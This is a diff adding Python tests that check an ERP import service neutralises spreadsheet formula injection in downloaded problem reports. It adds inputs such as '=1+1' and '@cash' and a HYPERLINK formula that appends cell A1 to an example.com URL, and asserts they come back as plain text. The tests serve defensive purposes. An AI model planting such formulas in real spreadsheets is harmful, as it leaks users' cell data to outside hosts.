@@ -617,7 +617,7 @@ def test_purge_expired_after_7_days(owner: ErpUser, test_kind: None, prod_engine
 
 def test_problems_download_has_explanation_column(owner: ErpUser, test_kind: None):
     owner.ready()
-    rows = [*LABELED, ["A3", "-1", "cash"], ["A4", "x", "cash"]]
+    rows = [*LABELED, ["A3", "-1", "cash"], ["A4", "x", "cash"], ["=1+1", "-2", "@cash"]]
     batch_id = _upload(owner, _csv(rows, "cp950"))
     res = owner.get(f"{BATCHES}/{batch_id}/problems")
     assert res.status_code == 200, res.text
@@ -627,6 +627,9 @@ def test_problems_download_has_explanation_column(owner: ErpUser, test_kind: Non
     assert got[1][3] == ""
     assert got[3][3] == "數量不能是負數"
     assert "數量" in got[4][3]
+    # 防公式注入：像公式的文字前面加 `'`，負數照原樣
+    assert got[3][1] == "-1"
+    assert got[5][:3] == ["'=1+1", "-2", "'@cash"]
 
     xlsx_rows: list[list[Any]] = [
         ["商品編號", "數量", "付款方式"],
@@ -644,6 +647,24 @@ def test_problems_download_has_explanation_column(owner: ErpUser, test_kind: Non
     assert ws.cell(3, 4).value == "數量不能是負數"
     assert ws.cell(3, 2).fill.fgColor.rgb.endswith("FFC7CE")
     assert ws.cell(2, 2).fill.fgColor.rgb in (None, "00000000")
+
+
+def test_problems_xlsx_writes_formula_like_text_as_text(owner: ErpUser, test_kind: None):
+    """上傳檔裡以 `=` 等開頭的文字寫回問題清單時仍是純文字，不會變成公式（T12 review I3）。"""
+    owner.ready()
+    formula = '=HYPERLINK("http://example.com/?"&A1,"點我")'
+    data = _xlsx([["商品編號", "數量", "付款方式"], ["A1", 3, "cash"], ["A2", -1, "cash"]])
+    wb = load_workbook(io.BytesIO(data))
+    cell = wb.active["A3"]
+    cell.value = formula
+    cell.data_type = "s"  # 上傳檔裡是文字（不是公式）
+    buf = io.BytesIO()
+    wb.save(buf)
+    batch_id = _upload(owner, buf.getvalue(), "sales.xlsx")
+    res = owner.get(f"{BATCHES}/{batch_id}/problems")
+    assert res.status_code == 200, res.text
+    out = load_workbook(io.BytesIO(res.content)).worksheets[0]["A3"]
+    assert (out.value, out.data_type) == (formula, "s")
 
 
 def test_import_permission(
